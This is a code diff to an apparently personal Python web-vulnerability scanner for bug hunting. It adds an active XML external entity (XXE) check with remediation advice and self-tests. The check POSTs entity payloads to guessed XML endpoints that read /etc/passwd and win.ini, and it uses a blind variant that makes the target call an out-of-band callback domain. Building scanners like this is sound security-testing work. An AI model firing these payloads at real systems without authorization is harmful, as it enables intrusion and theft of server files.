@@ -38,7 +38,7 @@ import uuid
 from datetime import date
 from urllib.parse import quote, urljoin, urlparse
 
-__version__ = "1.11.0"
+__version__ = "1.12.0"
 
 GOBIN = "C:/Users/jeje/go/bin"
 SQLMAP = shutil.which("sqlmap") or "sqlmap.exe"
@@ -840,6 +840,71 @@ def scan_ssti(urls):
     return hits
 
 
+# --- XML external entity (XXE) ---
+# black-box XXE: POST an XML document with an external entity to endpoints that may parse XML.
+# CONFIRMED only on real file-content reflection (reuses _is_lfi) or a real OOB callback -- so
+# it is FP-free. Honest: black-box hit-rate is low (needs an XML-accepting endpoint), but when
+# one exists this catches it. In-band tries unix + windows targets (like scan_lfi).
+XXE_FILES = ("file:///etc/passwd", "file:///C:/Windows/win.ini")
+# classic XML/SOAP endpoints worth a direct probe (an XML parser is rarely a crawled GET link).
+XXE_PATHS = ("/xmlrpc.php", "/soap", "/services", "/api/xml", "/ws", "/xml")
+
+
+def _xxe_doc(system_uri):
+    """A minimal XXE document that pulls `system_uri` into the body via an external entity."""
+    return '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "%s">]><r>&xxe;</r>' % system_uri
+
+
+def _xxe_post(target, doc):
+    time.sleep(_delay_s())
+    return run(["curl", "-sS", "-m", "12", "-X", "POST", "-A", "BugHunter-scan",
+                "-H", "Content-Type: application/xml", "--data-binary", doc]
+               + _header_args() + [target], timeout=20)
+
+
+def scan_xxe(base_url, urls, oob=None):
+    """ACTIVE: POST an XXE document to classic XML endpoints (xmlrpc/soap/...) on the base plus
+    any crawled endpoints; CONFIRMED (high) on real file-content reflection, or (blind) on a
+    real OOB callback with --oob. Non-destructive (one POST per payload). Low black-box hit-rate
+    but FP-free -- it only fires on proof."""
+    base = base_url.rstrip("/")
+    cands, seen_path = [], set()
+    for u in [base + p for p in XXE_PATHS] + list(urls):
+        key = u.split("?")[0]
+        if key not in seen_path:
+            seen_path.add(key)
+            cands.append(u)
+    cands = cands[:20]  # shortcut: cap 20 endpoints (keep it cheap; XML parsers are rare)
+    hits, seen = [], set()
+    for u in cands:                                   # in-band file read
+        for f in XXE_FILES:
+            body = _xxe_post(u, _xxe_doc(f))
+            if not body.startswith("__ERR__") and _is_lfi(body):
+                seen.add(u)
+                hits.append({"severity": "high", "name": "XML external entity (XXE) -- file read",
+                             "detail": "endpoint parses XML and resolved an external entity: %s" % u[:180],
+                             "confirmed": True})
+                break
+    if oob:                                           # blind via OOB callback
+        token_map = {}
+        for u in cands:
+            if u in seen:
+                continue
+            dom = oob.domain()
+            token_map[dom] = u
+            _xxe_post(u, _xxe_doc("http://" + dom + "/"))
+        time.sleep(5)  # shortcut: single poll after a short wait; callbacks are usually immediate
+        got = oob.poll()
+        for dom, u in token_map.items():
+            label = dom.split(".", 1)[0]
+            if any(h.startswith(label) for h in got) and u not in seen:
+                seen.add(u)
+                hits.append({"severity": "high", "name": "XML external entity (XXE) -- blind (OOB)",
+                             "detail": "the endpoint's XML parser called our canary %s: %s" % (dom, u[:160]),
+                             "confirmed": True})
+    return hits
+
+
 # --- access control / IDOR (2-account replay) ---
 # object-addressing URLs: a numeric path segment, an *id* query param, or a UUID.
 OBJ_ID_RE = re.compile(r"/\d+(?:/|$)|[?&][^=&]*id[^=&]*=|[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-")
@@ -1036,7 +1101,8 @@ def scan_dast(url, oob=None):
         with os.fdopen(fd, "w", encoding="utf-8") as f:
             f.write("\n".join(urls))
         findings = (scan_open_redirect(urls) + scan_ssrf(urls, oob)
-                    + scan_lfi(urls) + scan_cmdi(urls, oob) + scan_ssti(urls))
+                    + scan_lfi(urls) + scan_cmdi(urls, oob) + scan_ssti(urls)
+                    + scan_xxe(url, urls, oob))
         dfx = run([GOBIN + "/dalfox.exe", "file", path, "--format", "plain",
                    "--no-color", "--no-spinner", "--worker", str(_dalfox_workers())]
                   + _header_args(), timeout=600)
@@ -1048,7 +1114,7 @@ def scan_dast(url, oob=None):
         if not smap.startswith("__ERR__"):
             findings += _parse_sqlmap(smap)
         return findings, ("fuzzed %d parameterized URL(s) (dalfox XSS + sqlmap SQLi + "
-                          "open-redirect + SSRF + path-traversal + SSTI%s)"
+                          "open-redirect + SSRF + path-traversal + SSTI + XXE%s)"
                           % (len(urls), " + blind cmdi/OOB" if oob else ""))
     finally:
         try:
@@ -1212,6 +1278,7 @@ FIXES = [
     ("command injection", "Never pass user input to a shell; use parameterized process APIs (no shell=True), allowlist inputs, and reject shell metacharacters."),
     ("ssrf", "Allowlist outbound hosts/schemes; block link-local & private ranges (169.254.0.0/16, 127.0.0.0/8, 10/8, 192.168/16) and the cloud-metadata IP; do not follow user-controlled redirects server-side."),
     ("host header", "Build absolute URLs (reset links, redirects, canonical tags) from a server-side allowlist of known hosts; never trust the Host / X-Forwarded-Host request header."),
+    ("external entity", "Disable DTD processing and external-entity resolution in the XML parser (disallow-doctype-decl / FEATURE_SECURE_PROCESSING, or a hardened parser like defusedxml)."),
 ]
 
 
@@ -1692,6 +1759,11 @@ def self_test():
     assert not _is_ssti("Hello {{7919*7907}}!", "62615533")
     assert _ssti_candidates(["https://x.com/p?name=a&z=1"]) == [("https://x.com/p?name=a&z=1", "name")]
     assert _fix_for("Server-side template injection (SSTI)") != FIXES_FALLBACK
+    # XXE: builds an external-entity doc; file-content reflection reuses the LFI marker (FP-free)
+    assert '<!ENTITY xxe SYSTEM "file:///etc/passwd">' in _xxe_doc("file:///etc/passwd")
+    assert "&xxe;" in _xxe_doc("http://c.oast.fun/")
+    assert _is_lfi("<r>root:x:0:0:root:/root:/bin/bash</r>")  # the same confirm path scan_xxe uses
+    assert _fix_for("XML external entity (XXE) -- file read") != FIXES_FALLBACK
     # CSRF: POST form without a token -> gap; token present or GET form -> none
     assert _csrf_gaps('<form method="post"><input name="email"></form>') == 1
     assert _csrf_gaps('<form method="post"><input type="hidden" name="csrf_token"></form>') == 0
@@ -1778,7 +1850,8 @@ def live_test():
         assert any("Path traversal" in n for n in names), "live-test FAILED: DAST missed LFI"
         assert any("template injection" in n.lower() for n in names), "live-test FAILED: DAST missed SSTI"
         assert any("Host header injection" in n for n in names), "live-test FAILED: missed Host-header injection"
-        print("live-test OK (XSS + SQLi + IDOR + LFI + SSTI + Host-header all caught end-to-end)")
+        assert any("XXE" in n for n in names), "live-test FAILED: DAST missed XXE"
+        print("live-test OK (XSS + SQLi + IDOR + LFI + SSTI + Host-header + XXE all caught end-to-end)")
     finally:
         AUTH["cookie"] = ""
         AUTH_B["cookie"] = ""
